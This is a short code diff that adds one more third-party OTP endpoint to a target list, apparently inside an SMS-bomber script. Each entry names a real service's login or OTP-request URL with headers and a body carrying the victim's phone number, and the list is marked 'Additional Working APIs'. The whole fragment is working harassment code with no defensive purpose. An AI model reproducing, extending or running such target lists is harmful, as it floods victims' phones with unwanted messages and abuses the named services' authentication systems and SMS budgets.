@@ -20,6 +20,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [ 
+    a("Rwa-2i4","SMS","https://rwa-2i4.pages.dev/api/auth/login/otp/request","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json","x-requested-with":"fetch"},J({"identifier":n})),
 a("GoKwik SMS","SMS","https://gkx.gokwik.co/v3/gkstrict/auth/otp/send","POST",{"Content-Type":"application/json"},J({"phone":n,"country":"in"})),
 a("NewMe SMS","SMS","https://prodapi.newme.asia/web/otp/request","POST",{"Content-Type":"application/json"},J({"mobile_number":n,"resend_otp_request":true})),
 // === Additional Working APIs ===
